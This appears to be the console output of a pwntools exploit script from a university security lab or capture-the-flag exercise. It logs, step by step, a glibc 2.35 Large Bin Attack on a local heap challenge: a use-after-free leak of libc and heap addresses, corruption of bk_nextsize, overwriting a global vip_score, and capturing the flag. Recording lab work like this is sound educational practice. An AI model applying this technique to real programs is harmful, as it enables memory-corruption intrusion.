@@ -1,0 +1,32 @@
+################ pwntools exp 端到端攻击（Large Bin Attack -> 覆盖 vip_score -> flag）################
+
+$ python3 -W ignore::BytesWarning exp.py --record-input /mnt/f/软件系统与安全/_exp2_work/2b_assigned/assets/challenge_exp_input.bin
+[*] challenge      = /mnt/f/软件系统与安全/_exp2_work/2b_assigned/src/challenge/challenge
+[*] &vip_score     = 0x4040e0  (.bss, -no-pie 固定地址)
+[*] VIP_THRESHOLD  = 0x10000
+[x] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2b_assigned/src/challenge/challenge'
+[+] Starting local process '/mnt/f/软件系统与安全/_exp2_work/2b_assigned/src/challenge/challenge': pid 4080
+[*] [0] 攻击前 vip_score = 0
+[*] [1] 构造堆布局：p1(0x430) | guard | p2(0x420) | guard
+[*] [2] free(p1) 后 malloc(0x438)，把 p1 整理进 large bin(64)
+[*] [3] free(p2)，p2 进入 unsorted bin，等待下一次整理
+[*] [4] UAF show(0) 泄露（note size = 1064）:
+[*]     p1->fd          = 0x7f596281b0d0
+[*]     p1->bk          = 0x7f596281b0d0
+[*]     p1->fd_nextsize = 0x2dc21290
+[*]     p1->bk_nextsize = 0x2dc21290
+[+] libc leak = 0x7f596281b0d0 (large bin head)
+[+] heap leak = 0x2dc21290 (p1 chunk)
+[*] [5] UAF edit(0)：p1->bk_nextsize = &vip_score - 0x20 = 0x4040c0
+[*] [6] malloc(0x438) 触发 unsorted bin 整理：p2(0x420) 插入 large bin(64)
+[*]     0x420 < 0x430 -> glibc 2.35 的 "smallest" 分支不做 bk_nextsize 检查
+[*]     执行 victim->bk_nextsize->fd_nextsize = victim，即 *(vip_score) = p2 chunk
+[+] [7] 程序输出: VIP check passed! vip_score = 767694560 (0x2dc216e0) >= 0x10000
+[+]     vip_score 被覆盖为 0x2dc216e0，等于 p2 chunk 地址 0x2dc216e0
+[+] [8] 收到 flag: flag{L4rge_B1n_4tt4ck_1n_gl1bc_2.35_NoteVault}
+[+] flag 与 flag.txt 内容一致，利用成功
+[*] Process '/mnt/f/软件系统与安全/_exp2_work/2b_assigned/src/challenge/challenge' stopped with exit code 0 (pid 4080)
+[*] 已把本次发送的输入记录到 /mnt/f/软件系统与安全/_exp2_work/2b_assigned/assets/challenge_exp_input.bin（供 gdb 重放）
+
+[RESULT] flag = flag{L4rge_B1n_4tt4ck_1n_gl1bc_2.35_NoteVault}
+[exit code: 0]
